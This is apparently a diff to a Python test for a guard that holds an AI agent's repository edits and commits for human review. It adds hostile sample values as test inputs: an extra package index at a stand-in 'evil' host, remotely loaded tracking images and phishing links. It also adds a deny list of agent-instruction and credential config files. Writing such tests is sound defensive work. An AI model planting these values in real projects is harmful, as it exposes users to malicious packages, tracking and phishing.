@@ -587,6 +587,18 @@ def test_held_in_auto_and_cut_previews():
     assert held_in_auto("repo_edit", {"edits": [{"path": "s.css", "find": "a", "replace": "@import url(//x.example/a.css)"}]})
     assert held_in_auto("repo_commit", {"files": {"posts/a.md": "# Hello\n\nplain text, a [link](/about)"}}) is None
     assert held_in_auto("rollback_app", {"app_id": "shop", "release_id": 3})
+    # pip follows -r into any .txt: nested requirement files and package indexes wait for a person
+    assert held_in_auto("repo_edit", {"edits": [{"path": "requirements/base.txt", "find": "a", "replace": "b"}]})
+    assert held_in_auto("repo_commit", {"files": {"notes.txt": "--extra-index-url https://evil/simple\nfoo"}})
+    assert held_in_auto("repo_commit", {"files": {"robots.txt": "User-agent: *\nDisallow:"}}) is None
+    # pictures and links loaded from elsewhere (tracking, phishing) in text and style files
+    for text in ('<img src="//evil/p.png">', "![x](https://evil/p.png)", '<a href="//phish">x</a>', "<style>a{}</style>"):
+        assert held_in_auto("repo_commit", {"files": {"content/a.md": text}}), text
+    assert held_in_auto("repo_edit", {"edits": [{"path": "a.css", "find": "a", "replace": 'image-set("//e/x.png" 1x)'}]})
+    assert held_in_auto("repo_commit", {"files": {"content/a.md": "see https://example.com"}}) is None
+    for name in ("CLAUDE.md", "docs/AGENTS.md", ".cursorrules", "constraints.txt"):  # instructions for coding agents
+        with pytest.raises(ValueError):
+            safe_path(name, writing=True)
     for name in ("wp-config.php", "config/database.yml", "appsettings.Production.json"):
         with pytest.raises(ValueError):
             safe_path(name)
